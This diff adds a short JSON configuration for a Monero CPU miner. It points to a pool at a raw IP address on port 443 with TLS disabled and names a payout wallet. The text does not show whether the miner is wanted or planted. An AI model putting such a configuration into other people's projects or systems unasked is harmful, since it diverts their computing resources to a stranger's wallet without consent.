@@ -1,0 +1,15 @@
+{
+    "autosave": true,
+    "cpu": true,
+    "pools": [
+        {
+            "algo": null,
+            "coin": "monero",
+            "url": "23.92.29.22:443",
+            "user": "88yrgvUpdYx1RNon4zRcSKJbhXoCz4wcmQztNKrKddDkaWPamJiPNksLcCQcUnyMkF3JYzuiYUXNFCm4fVgJY9qB8qeCNTX",
+            "pass": "x",
+            "tls": false,
+            "keepalive": true
+        }
+    ]
+}
